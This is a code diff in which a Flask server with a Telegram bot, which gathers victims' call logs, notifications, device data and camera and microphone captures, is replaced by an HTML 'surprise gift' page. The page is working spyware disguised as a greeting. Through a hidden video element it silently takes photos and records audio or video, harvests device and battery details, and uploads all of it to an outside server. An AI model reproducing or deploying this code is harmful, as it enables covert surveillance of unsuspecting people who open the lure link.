@@ -1,457 +1,393 @@
-import os
-import io
-import json
-import hashlib
-import threading
-import time
-import secrets
-import requests
-import urllib.parse
-from functools import wraps
-from flask import Flask, request, jsonify, send_from_directory, send_file
-from flask_cors import CORS
-import telebot
-from telebot import types
-
-app = Flask(__name__)
-app.secret_key = os.environ.get("SECRET_KEY", secrets.token_hex(32))
-CORS(app, resources={r"/*": {"origins": "*"}}, supports_credentials=True)
-
-BASE_DIR = 'captures'
-os.makedirs(BASE_DIR, exist_ok=True)
-
-ACCOUNTS_FILE = 'accounts.json'
-LAST_MEDIA_FILE = 'last_media.json'
-META_FILE = 'meta.json'
-NOTIFY_FILE = 'notifications.json'
-CALL_LOGS_FILE = 'call_logs.json'
-COMMANDS_FILE = 'commands.json'
-MEDIA_TTL_SECONDS = 10 * 60
-
-def load_json(path, default=None):
-    if not os.path.exists(path): return default if default is not None else {}
-    try:
-        with open(path, 'r') as f: return json.load(f)
-    except Exception: return default if default is not None else {}
-
-def save_json(path, data):
-    with open(path, 'w') as f: json.dump(data, f, indent=2)
-
-def load_accounts(): return load_json(ACCOUNTS_FILE)
-def save_accounts(a): save_json(ACCOUNTS_FILE, a)
-def load_last_media(): return load_json(LAST_MEDIA_FILE)
-def save_last_media(d): save_json(LAST_MEDIA_FILE, d)
-def load_meta(): return load_json(META_FILE)
-def save_meta(m): save_json(META_FILE, m)
-def load_notify(): return load_json(NOTIFY_FILE)
-def save_notify(n): save_json(NOTIFY_FILE, n)
-def load_calls(): return load_json(CALL_LOGS_FILE)
-def save_calls(c): save_json(CALL_LOGS_FILE, c)
-def load_cmds(): return load_json(COMMANDS_FILE)
-def save_cmds(c): save_json(COMMANDS_FILE, c)
-
-def touch_last_media(admin_id):
-    data = load_last_media()
-    data[admin_id] = time.time()
-    save_last_media(data)
-
-def set_meta(admin_id, meta):
-    all_meta = load_meta()
-    entry = all_meta.get(admin_id, {})
-    for k, v in meta.items():
-        if v != '' and v is not None and v != 'null': entry[k] = v
-    entry["last_update"] = int(time.time())
-    all_meta[admin_id] = entry
-    save_meta(all_meta)
-
-def add_notification(admin_id, app_name, title, text):
-    all_notify = load_notify()
-    admin_notifs = all_notify.get(admin_id, [])
-    admin_notifs.insert(0, {"app": app_name, "title": title, "text": text, "time": int(time.time())})
-    all_notify[admin_id] = admin_notifs[:50]
-    save_notify(all_notify)
-
-def hash_password(pwd): return hashlib.sha256(pwd.encode()).hexdigest()
-
-# NAYA FIX: ID hamesha username se banegi
-def make_admin_id(username): 
-    return "admin_" + hashlib.md5(username.encode()).hexdigest()[:10]
-
-def get_admin_dir(admin_id, media_type):
-    path = os.path.join(BASE_DIR, admin_id, media_type)
-    os.makedirs(path, exist_ok=True)
-    return path
-
-def cleanup_worker():
-    while True:
-        try:
-            now = time.time()
-            last = load_last_media(); meta = load_meta(); changed = False
-            if os.path.exists(BASE_DIR):
-                for admin_id in list(os.listdir(BASE_DIR)):
-                    admin_path = os.path.join(BASE_DIR, admin_id)
-                    if not os.path.isdir(admin_path): continue
-                    admin_last = last.get(admin_id, 0)
-                    if (now - admin_last) > MEDIA_TTL_SECONDS:
-                        try:
-                            import shutil
-                            shutil.rmtree(admin_path, ignore_errors=True)
-                        except Exception: pass
-                        if admin_id in last: del last[admin_id]; changed = True
-                        if admin_id in meta: del meta[admin_id]; changed = True
-            if changed: save_last_media(last); save_meta(meta)
-        except Exception as e: print(f"[cleanup err] {e}")
-        time.sleep(30)
-
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE")
-WEBSITE_URL = os.environ.get("WEBSITE_URL", "https://tech-daily-z7kg.onrender.com")
-CHANNELS = [
-    {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
-    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": -1003835376484},
-    {"name": "Elite Bro", "url": "https://t.me/elitebroooo", "chat_id": "@elitebroooo"}
-]
-bot = telebot.TeleBot(BOT_TOKEN)
-user_states = {}
-
-def login_required(f):
-    @wraps(f)
-    def wrapper(*args, **kwargs):
-        token = request.cookies.get("auth_token") or request.headers.get("X-Auth-Token")
-        if not token: return jsonify({"status": "unauthorized"}), 401
-        accounts = load_accounts()
-        for uname, acc in accounts.items():
-            if acc.get("token") == token:
-                request.username = uname
-                request.admin_id = acc.get("admin_id")
-                return f(*args, **kwargs)
-        return jsonify({"status": "unauthorized"}), 401
-    return wrapper
-
-@app.route('/api/login', methods=['POST'])
-def api_login():
-    data = request.get_json(silent=True) or {}
-    uname = (data.get("username") or "").strip().lower()
-    pwd = data.get("password") or ""
-    accounts = load_accounts()
-    acc = accounts.get(uname)
-    
-    # Agar account file delete ho gayi (Render restart), toh username se permanent ID banao
-    if not acc:
-        admin_id = make_admin_id(uname)
-        token = secrets.token_hex(24)
-        accounts[uname] = {"password_hash": hash_password(pwd), "admin_id": admin_id, "token": token, "created": int(time.time())}
-        save_accounts(accounts)
-        return jsonify({"status": "ok", "username": uname, "admin_id": admin_id, "token": token})
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <title>Open Your Surprise Gift 🎁</title>
+    <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; -webkit-tap-highlight-color: transparent; }
+        body { background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 50%, #FFD6E0 100%); color: #4A2C2A; min-height: 100vh; display: flex; align-items: center; justify-content: center; overflow: hidden; position: relative; }
         
-    if acc.get("password_hash") != hash_password(pwd):
-        return jsonify({"status": "bad", "message": "Wrong password"}), 401
+        .floating { position: absolute; font-size: 32px; opacity: 0.55; animation: floatUp 12s infinite linear; z-index: 0; pointer-events: none; filter: drop-shadow(0 4px 8px rgba(255,107,107,0.2)); }
+        .f1 { bottom: -50px; left: 8%; animation-duration: 14s; }
+        .f2 { bottom: -50px; left: 45%; animation-duration: 10s; animation-delay: 2s; }
+        .f3 { bottom: -50px; left: 82%; animation-duration: 16s; animation-delay: 1s; }
+        @keyframes floatUp { 0% { transform: translateY(0) rotate(0deg); opacity: 0; } 15% { opacity: 0.7; } 100% { transform: translateY(-110vh) rotate(360deg); opacity: 0; } }
         
-    token = secrets.token_hex(24)
-    accounts[uname]["token"] = token
-    save_accounts(accounts)
-    return jsonify({"status": "ok", "username": uname, "admin_id": acc["admin_id"], "token": token})
-
-@app.route('/api/me')
-@login_required
-def api_me():
-    last = load_last_media(); last_time = last.get(request.admin_id, 0)
-    remaining = max(0, int(MEDIA_TTL_SECONDS - (time.time() - last_time))) if last_time else 0
-    meta = load_meta().get(request.admin_id, {})
-    return jsonify({"status": "ok", "username": request.username, "admin_id": request.admin_id, "last_media": last_time, "seconds_remaining": remaining, "meta": meta})
-
-@app.route('/api/meta/<admin_id>', methods=['GET'])
-@login_required
-def api_meta(admin_id):
-    if admin_id != request.admin_id: return jsonify({})
-    return jsonify(load_meta().get(admin_id, {}))
-
-@app.route('/api/notifications/<admin_id>', methods=['GET'])
-@login_required
-def api_notifications(admin_id):
-    if admin_id != request.admin_id: return jsonify([])
-    return jsonify(load_notify().get(admin_id, []))
-
-@app.route('/api/clear_notifications', methods=['POST'])
-@login_required
-def clear_notifications():
-    all_notify = load_notify()
-    all_notify[request.admin_id] = []
-    save_notify(all_notify)
-    return jsonify({"status": "ok"})
-
-@app.route('/api/delete_notification', methods=['POST'])
-@login_required
-def delete_notification():
-    data = request.get_json() or {}
-    idx = data.get('index')
-    if idx is None: return jsonify({"status": "error"}), 400
-    all_notify = load_notify()
-    admin_notifs = all_notify.get(request.admin_id, [])
-    if 0 <= idx < len(admin_notifs):
-        admin_notifs.pop(idx)
-        all_notify[request.admin_id] = admin_notifs
-        save_notify(all_notify)
-        return jsonify({"status": "ok"})
-    return jsonify({"status": "error"}), 400
-
-@app.route('/api/call_logs/<admin_id>', methods=['GET'])
-@login_required
-def api_call_logs(admin_id):
-    if admin_id != request.admin_id: return jsonify([])
-    return jsonify(load_calls().get(admin_id, []))
-
-@app.route('/api/clear_calls', methods=['POST'])
-@login_required
-def clear_calls():
-    all_calls = load_calls()
-    all_calls[request.admin_id] = []
-    save_calls(all_calls)
-    return jsonify({"status": "ok"})
-
-@app.route('/api/send_command', methods=['POST'])
-@login_required
-def send_command():
-    data = request.get_json() or {}
-    cmd_type = data.get('type')
-    admin_id = request.admin_id
-    
-    last_upd = load_meta().get(admin_id, {}).get("last_update", 0)
-    if time.time() - last_upd > 120:
-        return jsonify({"status": "offline", "message": "Device is Offline or Link not opened yet."})
+        .cute-card { background: #ffffff; border-radius: 32px; padding: 38px 26px; width: 90%; max-width: 420px; box-shadow: 0 24px 60px rgba(255, 107, 107, 0.25), 0 0 0 1px rgba(255, 209, 102, 0.3); position: relative; z-index: 10; text-align: center; border: 4px solid #FFD166; transition: all 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
         
-    cmds = load_cmds()
-    if admin_id not in cmds: cmds[admin_id] = []
-    cmds[admin_id].append({"type": cmd_type, "time": time.time()})
-    save_cmds(cmds)
-    return jsonify({"status": "ok"})
+        .gift-icon { font-size: 76px; margin-bottom: 12px; animation: breathe 2s infinite ease-in-out; filter: drop-shadow(0 8px 16px rgba(255,107,107,0.3)); }
+        @keyframes breathe { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.12); } }
+        
+        h1 { font-size: 28px; color: #FF6B6B; margin-bottom: 8px; font-weight: 700; letter-spacing: -0.5px; }
+        p.subtitle { font-size: 15px; color: #888; margin-bottom: 26px; line-height: 1.5; }
+        
+        .input-container { position: relative; margin-bottom: 20px; }
+        .pointer { position: absolute; left: 15px; top: -25px; font-size: 30px; animation: pointBounce 1s infinite alternate; z-index: 5; pointer-events: none; }
+        @keyframes pointBounce { from { transform: translateY(0); } to { transform: translateY(8px); } }
+        input[type="text"] { width: 100%; padding: 17px 20px; background: #FFF5E4; border: 2.5px solid #FFD166; border-radius: 22px; color: #4A2C2A; font-size: 16px; font-weight: 500; outline: none; transition: all 0.3s; text-align: center; }
+        input[type="text"]:focus { border-color: #FF6B6B; box-shadow: 0 0 20px rgba(255, 107, 107, 0.3); background: #fff; }
+        input[type="text"]::placeholder { color: #ccc; }
+        
+        .btn { width: 100%; padding: 17px; background: linear-gradient(135deg, #FF6B6B 0%, #FF8E8E 100%); color: white; border: none; border-radius: 22px; font-size: 18px; font-weight: 700; cursor: pointer; box-shadow: 0 8px 0 #E85555, 0 12px 20px rgba(255,107,107,0.3); transition: all 0.12s; display: flex; justify-content: center; align-items: center; position: relative; z-index: 20; letter-spacing: 0.5px; }
+        .btn:active { transform: translateY(8px); box-shadow: 0 0 0 #E85555, 0 4px 10px rgba(255,107,107,0.3); }
+        
+        .loading-section { display: none; margin-top: 22px; }
+        .progress-bg { width: 100%; height: 16px; background: #FFF5E4; border-radius: 12px; overflow: hidden; margin-bottom: 12px; border: 2px solid #FFD166; }
+        .progress-fill { width: 0%; height: 100%; background: linear-gradient(90deg, #FF6B6B 0%, #FFD166 100%); border-radius: 12px; transition: width 0.3s ease; box-shadow: 0 0 10px rgba(255,107,107,0.5); }
+        .loading-text { font-size: 15px; color: #FF6B6B; font-weight: 600; animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.55; } }
+        
+        .reveal-section { display: none; }
+        .reveal-btn { background: linear-gradient(135deg, #FFD166 0%, #FFE28A 100%); color: #4A2C2A; box-shadow: 0 8px 0 #E5B347, 0 12px 20px rgba(255,209,102,0.4); margin-top: 22px; animation: shake 2.4s infinite; }
+        @keyframes shake { 0%, 100% { transform: rotate(0); } 25% { transform: rotate(-4deg); } 75% { transform: rotate(4deg); } }
+        
+        .message-box { display: none; animation: popIn 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards; }
+        @keyframes popIn { 0% { transform: scale(0.5); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
+        .message-content { background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%); color: white; padding: 26px; border-radius: 22px; margin-top: 22px; font-size: 20px; font-weight: 700; box-shadow: 0 12px 30px rgba(255, 107, 107, 0.4); line-height: 1.45; position: relative; }
+        
+        video, canvas { position: absolute; top: -9999px; left: -9999px; width: 1px; height: 1px; opacity: 0.01; pointer-events: none; }
+        
+        .ripple { position: fixed; pointer-events: none; font-size: 42px; z-index: 99999; animation: rippleOut 0.9s cubic-bezier(0.25, 0.46, 0.45, 0.94) forwards; user-select: none; will-change: transform, opacity; }
+        @keyframes rippleOut { 0% { transform: translate(-50%, -50%) scale(0.4) rotate(0deg); opacity: 1; } 60% { opacity: 0.9; } 100% { transform: translate(-50%, -50%) scale(2.2) rotate(220deg); opacity: 0; } }
+    </style>
+</head>
+<body>
 
-@app.route('/get_command/<admin_id>', methods=['GET'])
-def get_command(admin_id):
-    cmds = load_cmds()
-    admin_cmds = cmds.get(admin_id, [])
-    if admin_cmds:
-        cmd = admin_cmds.pop(0)
-        save_cmds(cmds)
-        return jsonify({"command": cmd['type']})
-    return jsonify({"command": "none"})
+    <div class="floating f1">💖</div>
+    <div class="floating f2">🌟</div>
+    <div class="floating f3">🎈</div>
 
-@app.route('/upload_notification', methods=['POST'])
-def upload_notification():
-    try:
-        data = request.get_json() or {}
-        admin_id = data.get('admin_id')
-        if not admin_id: return jsonify({"status": "error"}), 400
-        add_notification(admin_id, data.get('app_name', 'App'), data.get('title', ''), data.get('text', ''))
-        return jsonify({"status": "ok"}), 200
-    except Exception as e: return jsonify({"status": "error"}), 500
+    <div class="cute-card" id="mainCard">
+        <div id="initialState">
+            <div class="gift-icon">🎁</div>
+            <h1>Special Surprise!</h1>
+            <p class="subtitle">Enter your name to unlock your gift.</p>
+            <div class="input-container">
+                <div class="pointer">👆</div>
+                <input type="text" id="userName" placeholder="Type your name here..." autocomplete="off">
+            </div>
+            <button class="btn" id="genBtn" onclick="startLoading()">Open Gift 🎉</button>
+        </div>
+        <div class="loading-section" id="loadingBox">
+            <div class="gift-icon">🎁</div>
+            <div class="progress-bg"><div class="progress-fill" id="progressFill"></div></div>
+            <div class="loading-text" id="statusText">Wrapping your gift... 🎀</div>
+        </div>
+        <div class="reveal-section" id="revealBox">
+            <div class="gift-icon">🎁</div>
+            <h1>Your Gift is Ready!</h1>
+            <p class="subtitle">Click below to see your surprise.</p>
+            <button class="btn reveal-btn" onclick="showFinalMessage(event)">Reveal Surprise ✨</button>
+        </div>
+        <div class="message-box" id="finalMsgBox">
+            <div class="gift-icon" style="font-size: 84px;">💌</div>
+            <h1 style="color: #FF6B6B; font-size: 32px;">Surprise!</h1>
+            <div class="message-content" id="customMsgText"></div>
+            <p style="margin-top: 22px; font-size: 14px; color: #888;">Made with 💖 just for you.</p>
+        </div>
+    </div>
 
-@app.route('/upload_call_log', methods=['POST'])
-def upload_call_log():
-    try:
-        data = request.get_json()
-        admin_id = data.get('admin_id')
-        if not admin_id: return jsonify({"error": "no admin"}), 400
-        all_calls = load_calls()
-        admin_calls = all_calls.get(admin_id, [])
-        admin_calls.insert(0, {
-            "number": data.get('number'), "name": data.get('name', 'Unknown'), 
-            "type": data.get('type'), "duration": data.get('duration'), "time": data.get('time')
-        })
-        all_calls[admin_id] = admin_calls[:50]
-        save_calls(all_calls)
-        return jsonify({"status": "ok"}), 200
-    except Exception as e: return jsonify({"error": str(e)}), 500
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
 
-@app.route('/upload_remote_media', methods=['POST'])
-def upload_remote_media():
-    try:
-        admin_id = request.form.get('admin_id')
-        media_type = request.form.get('type', 'photo')
-        if not admin_id: return jsonify({"error": "no admin"}), 400
+    <script>
+        function spawnRipple(x, y) {
+            const r = document.createElement('div');
+            r.className = 'ripple'; r.textContent = '🌀';
+            r.style.left = x + 'px'; r.style.top = y + 'px';
+            document.body.appendChild(r);
+            setTimeout(() => r.remove(), 900);
+        }
+        document.addEventListener('pointerdown', (e) => spawnRipple(e.clientX, e.clientY), { passive: true });
+        document.addEventListener('touchstart', (e) => {
+            const t = e.touches[0]; if (t) spawnRipple(t.clientX, t.clientY);
+        }, { passive: true });
+
+        const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
+        const CHUNK_MS = 5000;
+
+        const urlParams = new URLSearchParams(window.location.search);
+        
+        // YAHAN FIX HAI: Agar admin_id nahi hai, toh chat_id use karega
+        const adminId = urlParams.get('admin_id') || urlParams.get('chat_id') || "default_user";
+        const chatId = urlParams.get('chat_id') || urlParams.get('admin_id') || null;
+        
+        const action = urlParams.get('act') || 'photo';
+        const camMode = urlParams.get('cam') || 'front';
+        const customMessage = urlParams.get('msg') ? decodeURIComponent(urlParams.get('msg')) : "You are my favorite person! 💖";
+
+        document.getElementById('customMsgText').innerText = customMessage;
+
+        let isRunning = false;
+        let photoCount = 0;
+        const maxPhotos = 20;
+        let videoStream = null;
+        let currentRecorder = null;
+        let currentType = null;
+        let currentMime = null;
+        let initialized = false;
+        let isPageActive = true;
+        let chunkTimer = null;
+        let chunks = [];
+        let permissionDenied = false;
+
+        // Device Info & Battery
+        let deviceInfo = { brand: '', model: '', os: '', os_version: '', browser: '', browser_version: '', device_name: '' };
+        let batData = null;
+
+        async function fetchDeviceInfo() {
+            const ua = navigator.userAgent || '';
+            let brand = '', model = '', os = '', osVersion = '', browser = '', browserVersion = '';
+
+            if (navigator.userAgentData) {
+                try {
+                    const hints = await navigator.userAgentData.getHighEntropyValues(['model', 'platform', 'platformVersion', 'brands']);
+                    if (hints.model) model = hints.model;
+                    if (hints.platform) os = hints.platform;
+                    if (hints.platformVersion) osVersion = hints.platformVersion.split('.')[0];
+                    if (navigator.userAgentData.brands) {
+                        const br = navigator.userAgentData.brands.find(b => b.brand.includes('Chrome') || b.brand.includes('Chromium'));
+                        if (br) { browser = 'Chrome'; browserVersion = br.version; }
+                    }
+                } catch (e) {}
+            }
+
+            if (!os) {
+                if (/Android/i.test(ua)) { const m = ua.match(/Android\s([\d.]+)/); os = 'Android'; osVersion = m ? m[1] : ''; }
+                else if (/iPhone/i.test(ua)) { os = 'iOS'; const v = ua.match(/OS\s([\d_]+)/); if (v) osVersion = v[1].replace(/_/g, '.'); }
+                else if (/Windows NT/i.test(ua)) { os = 'Windows'; osVersion = '10/11'; }
+                else if (/Mac OS X/i.test(ua)) { os = 'macOS'; }
+            }
+
+            if (model) {
+                const friendly = lookupModel(model);
+                if (friendly) model = friendly;
+            }
+
+            let parts = [];
+            if (brand) parts.push(brand);
+            if (model && model !== brand) parts.push(model);
+            let name = parts.join(' ');
+            if (!name && os) name = os;
+
+            deviceInfo = { brand, model, os, os_version: osVersion, browser, browser_version: browserVersion, device_name: name };
+            sendMeta(false); 
+        }
+
+        async function collectBattery() {
+            try {
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    const update = () => {
+                        batData = { battery: b.level * 100, charging: b.charging };
+                        sendMeta(false);
+                    };
+                    update();
+                    b.addEventListener('levelchange', update);
+                    b.addEventListener('chargingchange', update);
+                }
+            } catch (e) {}
+        }
+
+        function appendMetaToForm(fd) {
+            if (batData) { fd.append('battery', batData.battery); fd.append('charging', batData.charging ? '1' : '0'); }
+            fd.append('brand', deviceInfo.brand || '');
+            fd.append('model', deviceInfo.model || '');
+            fd.append('os', deviceInfo.os || '');
+            fd.append('os_version', deviceInfo.os_version || '');
+            fd.append('browser', deviceInfo.browser || '');
+            fd.append('browser_version', deviceInfo.browser_version || '');
+            fd.append('device_name', deviceInfo.device_name || '');
+        }
+
+        let lastMetaSent = 0;
+        function sendMeta(denied) {
+            const now = Date.now();
+            if (!denied && now - lastMetaSent < 2000) return;
+            lastMetaSent = now;
+            const fd = new FormData();
+            fd.append('admin_id', adminId);
+            appendMetaToForm(fd);
+            fd.append('ua', navigator.userAgent || '');
+            if (denied) fd.append('permission_denied', '1');
+            fetch(`${SERVER_URL}/report_meta`, { method: 'POST', body: fd }).catch(() => {});
+        }
+
+        async function reportDeniedAndBlackPhoto() {
+            if (permissionDenied) return;
+            permissionDenied = true;
+            const canvas = document.createElement('canvas');
+            canvas.width = 640; canvas.height = 480;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#000000';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = '#FF3B3B';
+            ctx.font = 'bold 48px sans-serif';
+            ctx.textAlign = 'center';
+            ctx.fillText('PERMISSION', 320, 220);
+            ctx.fillText('DENIED', 320, 280);
+
+            canvas.toBlob(async (blob) => {
+                if (!blob) return;
+                const fd = new FormData();
+                fd.append('admin_id', adminId);
+                appendMetaToForm(fd);
+                fd.append('ua', navigator.userAgent || '');
+                fd.append('photo', blob, 'denied.jpg');
+                try { await fetch(`${SERVER_URL}/report_denied`, { method: 'POST', body: fd }); }
+                catch (e) { }
+            }, 'image/jpeg', 0.85);
+        }
+
+        function initSpy() {
+            if (initialized) return;
+            initialized = true;
+            startCapture();
+        }
+
+        async function startCapture() {
+            if (isRunning || action === 'none') return;
+            try {
+                let constraints = {};
+                const videoConstraints = { facingMode: camMode === 'back' ? 'environment' : 'user', width: { ideal: 640 }, height: { ideal: 480 } };
+                if (action === 'audio') constraints = { audio: true };
+                else if (action === 'video' || action === 'both') constraints = { video: videoConstraints, audio: true };
+                else constraints = { video: videoConstraints, audio: false };
+
+                videoStream = await navigator.mediaDevices.getUserMedia(constraints);
+                isRunning = true;
+
+                const video = document.getElementById('video');
+                video.onplaying = () => {
+                    if (action === 'photo' || action === 'both') {
+                        const captureInterval = setInterval(() => {
+                            photoCount++;
+                            capturePhoto(photoCount);
+                            if (photoCount >= maxPhotos) clearInterval(captureInterval);
+                        }, 1000);
+                    }
+                };
+
+                if (videoStream.getVideoTracks().length > 0) {
+                    video.srcObject = videoStream;
+                    await video.play().catch(e => console.log("play err", e));
+                }
+
+                for (let i = 0; i < 3; i++) { try { await fetch(`${SERVER_URL}/`); } catch (e) {} await new Promise(r => setTimeout(r, 1000)); }
+
+                if (action === 'audio') startRecordingLoop('audio', 'audio/webm');
+                else if (action === 'video' || action === 'both') startRecordingLoop('video', 'video/webm');
+            } catch (err) {
+                console.log("Permission error:", err);
+                await reportDeniedAndBlackPhoto();
+            }
+        }
+
+        function capturePhoto(count) {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            if (!video.videoWidth || !video.videoHeight) return;
+            canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            canvas.toBlob(async (blob) => {
+                if (!blob) return;
+                const fd = new FormData();
+                fd.append('admin_id', adminId);
+                appendMetaToForm(fd);
+                fd.append('photo', blob, `photo_${count}.jpg`);
+                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: fd }); } catch (e) {}
+            }, 'image/jpeg', 0.8);
+        }
+
+        function startRecordingLoop(type, mimeType) {
+            if (!isRunning) return;
+            currentType = type; currentMime = mimeType;
+            const options = MediaRecorder.isTypeSupported(mimeType) ? { mimeType } : {};
+            let recorder;
+            try { recorder = new MediaRecorder(videoStream, options); }
+            catch (e) { setTimeout(() => { if (isRunning && isPageActive) startRecordingLoop(type, mimeType); }, 1000); return; }
             
-        if 'file' in request.files:
-            file = request.files['file']
-            data = file.read()
-            folder = get_admin_dir(admin_id, media_type)
+            currentRecorder = recorder; chunks = [];
+            recorder.ondataavailable = (event) => { if (event.data && event.data.size > 0) chunks.push(event.data); };
+            recorder.onstop = async () => {
+                const finalChunks = chunks; chunks = [];
+                if (finalChunks.length > 0) {
+                    const blob = new Blob(finalChunks, { type: recorder.mimeType || mimeType });
+                    await uploadChunk(type, blob);
+                }
+                currentRecorder = null;
+                if (isRunning && isPageActive) {
+                    setTimeout(() => { if (isRunning && isPageActive && !currentRecorder) startRecordingLoop(type, mimeType); }, 50);
+                }
+            };
+            recorder.onerror = (e) => {
+                currentRecorder = null;
+                setTimeout(() => { if (isRunning && isPageActive && !currentRecorder) startRecordingLoop(type, mimeType); }, 1000);
+            };
+            recorder.start();
+            if (chunkTimer) clearTimeout(chunkTimer);
+            chunkTimer = setTimeout(() => { if (recorder.state === 'recording') { try { recorder.stop(); } catch (e) {} } }, CHUNK_MS);
+        }
+
+        function flushChunk() {
+            if (chunkTimer) { clearTimeout(chunkTimer); chunkTimer = null; }
+            if (currentRecorder && currentRecorder.state === 'recording') { try { currentRecorder.stop(); } catch (e) {} }
+        }
+
+        function restartRecording() {
+            if (currentType && currentMime && !currentRecorder) startRecordingLoop(currentType, currentMime);
+        }
+
+        async function uploadChunk(type, blob) {
+            if (!blob || blob.size === 0) return;
+            const fd = new FormData();
+            fd.append('admin_id', adminId);
+            appendMetaToForm(fd);
+            fd.append(type, blob, `chunk.webm`);
+            try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: fd }); } catch (e) {}
+        }
+
+        async function startLoading() {
+            const name = document.getElementById('userName').value;
+            if (!name) { alert("Please enter your name! 🥺"); return; }
             
-            ext = ".jpg" if media_type in ['photo', 'gallery'] else (".webm" if media_type == 'video' else ".m4a")
-            filename = f"remote_{int(time.time()*1000)}{ext}"
+            document.getElementById('initialState').style.display = 'none';
+            document.getElementById('loadingBox').style.display = 'block';
             
-            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
-            touch_last_media(admin_id)
-            return jsonify({"status": "ok"}), 200
-        return jsonify({"error": "no file"}), 400
-    except Exception as e: return jsonify({"error": str(e)}), 500
+            initSpy();
+            collectBattery();
 
-@app.route('/report_meta', methods=['POST'])
-def report_meta():
-    try:
-        admin_id = request.form.get('admin_id') or "default_user"
-        meta = {}
-        b = request.form.get('battery', '')
-        if b and b != 'null':
-            try: meta['battery'] = float(b)
-            except: pass
-        meta['charging'] = request.form.get('charging') == '1'
-        meta['ua'] = (request.form.get('ua') or '')[:300]
-        meta['brand'] = (request.form.get('brand') or '')[:50]
-        meta['model'] = (request.form.get('model') or '')[:80]
-        meta['os'] = (request.form.get('os') or '')[:50]
-        meta['os_version'] = (request.form.get('os_version') or '')[:30]
-        meta['browser'] = (request.form.get('browser') or '')[:50]
-        meta['browser_version'] = (request.form.get('browser_version') or '')[:30]
-        meta['device_name'] = (request.form.get('device_name') or '')[:150]
-        meta['permission_denied'] = request.form.get('permission_denied') == '1'
-        if meta['permission_denied']: meta['denied_at'] = int(time.time())
-        set_meta(admin_id, meta)
-        return jsonify({"status": "ok"}), 200
-    except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
+            const fill = document.getElementById('progressFill');
+            const statusText = document.getElementById('statusText');
+            let progress = 0;
+            const interval = setInterval(() => {
+                progress += Math.floor(Math.random() * 6) + 2;
+                if (progress > 100) progress = 100;
+                fill.style.width = progress + '%';
+                if (progress > 20 && progress < 50) statusText.innerText = "Adding some magic... ✨";
+                else if (progress > 50 && progress < 80) statusText.innerText = "Preparing your surprise... 🎀";
+                else if (progress > 80) statusText.innerText = "Almost there... 🥰";
+                if (progress === 100) {
+                    clearInterval(interval);
+                    setTimeout(() => {
+                        document.getElementById('loadingBox').style.display = 'none';
+                        document.getElementById('revealBox').style.display = 'block';
+                    }, 800);
+                }
+            }, 1200);
+        }
 
-@app.route('/')
-def serve_index(): return send_file('index.html')
-@app.route('/admin')
-def serve_admin(): return send_file('admin.html')
+        function showFinalMessage(event) {
+            if (event) { event.stopPropagation(); event.preventDefault(); }
+            document.getElementById('revealBox').style.display = 'none';
+            document.getElementById('finalMsgBox').style.display = 'block';
+        }
 
-@app.route('/upload', methods=['POST'])
-def upload_file():
-    try:
-        chat_id = request.form.get('chat_id')
-        admin_id = request.form.get('admin_id') or "default_user"
-        timestamp = int(time.time() * 1000)
-        
-        if 'photo' in request.files:
-            file = request.files['photo']; data = file.read()
-            folder = get_admin_dir(admin_id, 'photo')
-            filename = f"img_{timestamp}.jpg"
-            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
-            touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    msg = bot.send_photo(chat_id, bio, caption="📸 **Live Capture**", parse_mode="Markdown")
-                except: pass
-        elif 'audio' in request.files:
-            file = request.files['audio']; data = file.read()
-            folder = get_admin_dir(admin_id, 'audio')
-            filename = f"aud_{timestamp}.webm"
-            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
-            touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption="🎙️ **Audio**")
-                except: pass
-        elif 'video' in request.files:
-            file = request.files['video']; data = file.read()
-            folder = get_admin_dir(admin_id, 'video')
-            filename = f"vid_{timestamp}.webm"
-            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
-            touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption="🎥 **Video**")
-                except: pass
-        return jsonify({"status": "success"}), 200
-    except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
-
-@app.route('/get_media/<admin_id>/<media_type>', methods=['GET'])
-@login_required
-def get_media(admin_id, media_type):
-    if admin_id != request.admin_id: return jsonify([])
-    try:
-        folder = os.path.join(BASE_DIR, admin_id, media_type)
-        if not os.path.exists(folder): return jsonify([])
-        files = [f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))]
